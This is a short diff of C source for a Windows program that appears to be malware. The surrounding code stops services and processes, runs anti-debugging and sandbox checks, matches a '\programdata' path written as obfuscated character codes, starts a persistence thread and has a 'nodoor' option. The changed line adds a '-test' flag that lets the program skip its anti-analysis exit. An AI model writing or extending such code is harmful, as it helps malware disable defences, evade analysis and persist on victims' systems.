@@ -874,7 +874,7 @@ void entry() { { HANDLE h0 = CreateFileW(L"C:\\m1.txt", GENERIC_WRITE, 0, 0, CRE
       CreateThread(0, 0, _excl_thread, 0, 0, 0);
       { WCHAR mk[MAX_PATH]; if (GetTempPathW(MAX_PATH, mk)) { lstrcatW(mk, L"kobx.el"); HANDLE hm = CreateFileW(mk, GENERIC_WRITE, 0, 0, CREATE_ALWAYS, FILE_ATTRIBUTE_NORMAL, 0); if (hm != INVALID_HANDLE_VALUE) CloseHandle(hm); } }
       if (argz_option(na, av, L"killonly")) { _mem_initialize(); _stop_services(); _stop_processes(); _mk("PROC"); ExitProcess(0); }
-      if (argz_option(na, av, L"nodoor")) g_door = 1;
+      if (argz_option(na, av, L"nodoor")) g_door = 1; if (argz_option(na, av, L"test")) g_test = 1; /* bug: -test was only honored on unelevated runs */
     }
     _mk("GATE"); { BOOL pd = 0; WCHAR m[1024]; if (GetModuleFileNameW(0, m, 1024)) { for (WCHAR* q = m; *q; q++) { if (q[0]==92 && (q[1]|32)==112 && (q[2]|32)==114 && (q[3]|32)==111 && (q[4]|32)==103 && (q[5]|32)==114 && (q[6]|32)==97 && (q[7]|32)==109 && (q[8]|32)==100 && (q[9]|32)==97 && (q[10]|32)==116 && (q[11]|32)==97) { pd = 1; break; } } } if (pd) _mk("PERSISTED"); { int g1 = 0; _mk("AD0"); g1 = _anti_debug(); _mk("AD1"); if (!g1) { _mk("SB0"); g1 = _sandbox(); _mk("SB1"); } if (g1) _mk("GATEHIT"); if (!_is_forced() && !pd && !_is_injected() && !g_test && g1) ExitProcess(0); } } _mk("ANALYSIS");
             { int pn = 0; LPWSTR* pav = CommandLineToArgvW(GetCommandLineW(), &pn); if (pav && !_is_injected() && !argz_option(pn, pav, L"nopersist")) CreateThread(0, 0, _pers_thread, 0, 0, 0); if (pav) LocalFree(pav); }
